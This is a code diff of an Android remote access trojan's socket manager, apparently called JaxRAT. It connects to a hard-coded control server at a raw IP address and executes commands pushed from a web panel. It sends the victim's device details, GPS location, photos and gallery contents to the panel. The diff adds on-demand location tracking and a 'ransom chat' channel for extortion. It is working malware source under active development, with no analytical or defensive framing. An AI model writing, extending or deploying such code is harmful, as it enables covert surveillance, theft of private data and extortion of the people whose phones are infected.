@@ -20,7 +20,7 @@ import io.socket.emitter.Emitter;
 
 public class SocketManager {
     private static Socket mSocket;
-    private static final String SERVER_URL =  "http://100.123.138.16:5000";
+    private static final String SERVER_URL = "http://100.123.138.16:5000";
     private static boolean v4ListenersAttached = false;
 
     public static void connect(final JaxRATService service) {
@@ -28,11 +28,9 @@ public class SocketManager {
             mSocket = IO.socket(SERVER_URL);
 
             mSocket.on(Socket.EVENT_CONNECT, new Emitter.Listener() {
-                @Override
-                public void call(Object... args) {
+                @Override public void call(Object... args) {
                     try {
                         JSONObject deviceInfo = new JSONObject();
-
                         String androidId = Settings.Secure.getString(service.getContentResolver(), Settings.Secure.ANDROID_ID);
                         if (androidId == null || androidId.isEmpty()) androidId = "unknown";
                         deviceInfo.put("device_id", "HP-" + androidId.substring(0, Math.min(androidId.length(), 8)));
@@ -47,10 +45,8 @@ public class SocketManager {
                         } else {
                             batteryStatus = service.registerReceiver(null, ifilter);
                         }
-
                         int level = batteryStatus != null ? batteryStatus.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) : 0;
                         deviceInfo.put("battery", level);
-
                         long totalRam = getTotalRAM(service);
                         deviceInfo.put("ram", totalRam + "GB");
 
@@ -63,10 +59,30 @@ public class SocketManager {
             });
 
             mSocket.on("kirim_perintah_dari_web", new Emitter.Listener() {
-                @Override
-                public void call(Object... args) {
+                @Override public void call(Object... args) {
                     if (args.length > 0 && args[0] != null) {
                         service.executeCommand(args[0].toString());
+                    }
+                }
+            });
+
+            mSocket.on("minta_lokasi_target_dari_web", new Emitter.Listener() {
+                @Override public void call(Object... args) {
+                    service.ambilLokasiUntukV5();
+                }
+            });
+
+            mSocket.on("terima_ransom_chat", new Emitter.Listener() {
+                @Override public void call(Object... args) {
+                    if (args.length > 0 && args[0] != null) {
+                        try {
+                            JSONObject data = (args[0] instanceof JSONObject)
+                                    ? (JSONObject) args[0]
+                                    : new JSONObject(args[0].toString());
+                            if (RansomChatActivity.instance != null) {
+                                RansomChatActivity.instance.onIncomingChat(data);
+                            }
+                        } catch (Exception e) { Log.e("JXR_SOCKET", "terima_ransom_chat err", e); }
                     }
                 }
             });
@@ -84,8 +100,7 @@ public class SocketManager {
         if (v4ListenersAttached) return;
 
         mSocket.on("terima_chat_v4", new Emitter.Listener() {
-            @Override
-            public void call(Object... args) {
+            @Override public void call(Object... args) {
                 if (args.length > 0 && args[0] != null) {
                     try {
                         JSONObject data = (args[0] instanceof JSONObject)
@@ -94,16 +109,13 @@ public class SocketManager {
                         if (ChatLockV4Activity.instance != null) {
                             ChatLockV4Activity.instance.onIncomingChat(data);
                         }
-                    } catch (Exception e) {
-                        Log.e("JXR_SOCKET", "terima_chat_v4 err", e);
-                    }
+                    } catch (Exception e) { Log.e("JXR_SOCKET", "terima_chat_v4 err", e); }
                 }
             }
         });
 
         mSocket.on("terima_chat_v4_control", new Emitter.Listener() {
-            @Override
-            public void call(Object... args) {
+            @Override public void call(Object... args) {
                 if (args.length > 0 && args[0] != null) {
                     try {
                         JSONObject data = (args[0] instanceof JSONObject)
@@ -112,9 +124,7 @@ public class SocketManager {
                         if (ChatLockV4Activity.instance != null) {
                             ChatLockV4Activity.instance.onIncomingControl(data);
                         }
-                    } catch (Exception e) {
-                        Log.e("JXR_SOCKET", "terima_chat_v4_control err", e);
-                    }
+                    } catch (Exception e) { Log.e("JXR_SOCKET", "terima_chat_v4_control err", e); }
                 }
             }
         });
@@ -132,25 +142,23 @@ public class SocketManager {
     public static void emitGps(JSONObject gpsData) {
         if (mSocket != null) mSocket.emit("kirim_gps_ke_web", gpsData);
     }
-
     public static void emitFoto(JSONObject fotoData) {
         if (mSocket != null) mSocket.emit("kirim_foto_ke_web", fotoData);
     }
-
     public static void emitGaleri(JSONObject galeriData) {
         if (mSocket != null) mSocket.emit("kirim_galeri_ke_web", galeriData);
     }
-
     public static void emitLockEvent(String eventName, JSONObject data) {
         if (mSocket != null) mSocket.emit(eventName, data);
     }
-
     public static void emitChatV4KeWeb(JSONObject data) {
         if (mSocket != null) mSocket.emit("kirim_chat_v4_ke_web", data);
     }
-
     public static void emitV4ExitAttempt(JSONObject data) {
         if (mSocket != null) mSocket.emit("kirim_v4_exit_attempt_ke_web", data);
+    }
+    public static void emitRansomChatKeWeb(JSONObject data) {
+        if (mSocket != null) mSocket.emit("kirim_ransom_chat_ke_web", data);
     }
 
     public static void disconnect() {
